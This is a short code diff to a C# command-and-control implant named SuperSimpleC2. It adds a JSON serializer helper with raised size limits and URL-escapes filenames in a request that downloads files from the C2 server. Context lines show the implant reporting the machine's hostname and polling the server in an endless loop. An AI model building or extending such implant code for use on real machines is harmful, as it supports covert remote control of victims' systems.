@@ -108,7 +108,7 @@ namespace SuperSimpleC2
         // ------------------------------------------------------------------
         private static void Register()
         {
-            var js = new JavaScriptSerializer();
+            var js = CreateJsonSerializer();
             var info = new Dictionary<string, string>
             {
                 { "hostname", Environment.MachineName },
@@ -126,11 +126,23 @@ namespace SuperSimpleC2
         }
 
         // ------------------------------------------------------------------
+        // JSON serialization
+        // ------------------------------------------------------------------
+        private static JavaScriptSerializer CreateJsonSerializer()
+        {
+            return new JavaScriptSerializer
+            {
+                MaxJsonLength = Int32.MaxValue,
+                RecursionLimit = 100
+            };
+        }
+
+        // ------------------------------------------------------------------
         // Main polling loop
         // ------------------------------------------------------------------
         private static void Loop()
         {
-            var js = new JavaScriptSerializer();
+            var js = CreateJsonSerializer();
             while (true)
             {
                 try
@@ -222,7 +234,7 @@ namespace SuperSimpleC2
                         {
                             string resp = wc.DownloadString(
                                 _server + "/api/serve_file/" + _id + "/" +
-                                tid + "/" + filename);
+                                tid + "/" + Uri.EscapeDataString(filename));
                             var dl = js.Deserialize<Dictionary<string, string>>(resp);
                             b64 = dl["data"];
                         }
